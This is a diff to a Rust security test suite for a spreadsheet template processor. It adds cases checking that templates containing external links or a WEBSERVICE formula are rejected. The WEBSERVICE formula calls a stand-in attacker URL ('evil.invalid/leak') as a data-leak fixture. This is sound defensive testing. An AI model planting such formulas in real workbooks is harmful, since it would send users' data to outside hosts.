@@ -742,6 +742,60 @@ fn explicit_template_security_rejects_symlink_sensitive_bundle_xxe_zipbomb_trave
         "XXE <!ENTITY .xlsx MUST fail"
     );
 
+    // 6b. Template containing externalLinks or WEBSERVICE/DDE formulas MUST be rejected
+    let ext_link_tpl = tmp.dir.join("ext-link.xlsx");
+    let ext_link_zip = build_zip_store(&[
+        (
+            "[Content_Types].xml",
+            br#"<?xml version="1.0"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"/>"#,
+        ),
+        ("_rels/.rels", ROOT_RELS_XML.as_bytes()),
+        ("xl/externalLinks/externalLink1.xml", b"<externalLink/>"),
+    ]);
+    fs::write(&ext_link_tpl, &ext_link_zip).unwrap();
+    assert_eq!(
+        call_with_tpl(&ext_link_tpl)["ok"],
+        json!(false),
+        "externalLinks .xlsx MUST fail"
+    );
+
+    let webservice_sheet = r#"<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+<worksheet xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main">
+  <sheetData><row r="1"><c r="A1"><f>WEBSERVICE("http://evil.invalid/leak")</f></c></row></sheetData>
+</worksheet>"#;
+    let ws_ct = r#"<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">
+  <Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>
+  <Default Extension="xml" ContentType="application/xml"/>
+  <Override PartName="/xl/workbook.xml" ContentType="application/vnd.openxmlformats-officedocument.spreadsheetml.sheet.main+xml"/>
+  <Override PartName="/xl/worksheets/sheet1.xml" ContentType="application/vnd.openxmlformats-officedocument.spreadsheetml.worksheet+xml"/>
+</Types>"#;
+    let ws_wb = r#"<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+<workbook xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships">
+  <sheets><sheet name="Sheet1" sheetId="1" r:id="rId1"/></sheets>
+</workbook>"#;
+    let ws_rels = r#"<?xml version="1.0" encoding="UTF-8" standalone="yes"?>
+<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">
+  <Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/worksheet" Target="worksheets/sheet1.xml"/>
+</Relationships>"#;
+    let ws_tpl = tmp.dir.join("webservice-formula.xlsx");
+    fs::write(
+        &ws_tpl,
+        build_zip_store(&[
+            ("[Content_Types].xml", ws_ct.as_bytes()),
+            ("_rels/.rels", ROOT_RELS_XML.as_bytes()),
+            ("xl/workbook.xml", ws_wb.as_bytes()),
+            ("xl/_rels/workbook.xml.rels", ws_rels.as_bytes()),
+            ("xl/worksheets/sheet1.xml", webservice_sheet.as_bytes()),
+        ]),
+    )
+    .unwrap();
+    assert_eq!(
+        call_with_tpl(&ws_tpl)["ok"],
+        json!(false),
+        "WEBSERVICE() template formula MUST fail"
+    );
+
     // 7. ZIP entry path traversal (../escape.xml) MUST be rejected
     let trav_tpl = tmp.dir.join("traversal.xlsx");
     let trav_zip = build_zip_store(&[
@@ -939,7 +993,11 @@ fn multisheet_placeholder_template_with_shared_formula_falls_back_to_sheet_appen
             "import sys, zipfile
 with zipfile.ZipFile(sys.argv[1], 'r') as oz, zipfile.ZipFile(sys.argv[2], 'r') as nz:
     assert nz.testzip() is None
-    assert nz.read('xl/worksheets/sheet1.xml') == oz.read('xl/worksheets/sheet1.xml')
+    s1 = nz.read('xl/worksheets/sheet1.xml').decode('utf-8')
+    assert '{{' not in s1 and '}}' not in s1, f'raw placeholder leaked into sheet1: {s1}'
+    assert '回退模式客户' in s1, s1
+    assert '详见「自动算价明细」工作表' in s1, s1
+    assert 't=\"shared\"' in s1, f'shared formula must remain intact: {s1}'
     assert nz.read('xl/worksheets/sheet2.xml') == oz.read('xl/worksheets/sheet2.xml')
     assert 'xl/worksheets/sheet3.xml' in nz.namelist()
 ",
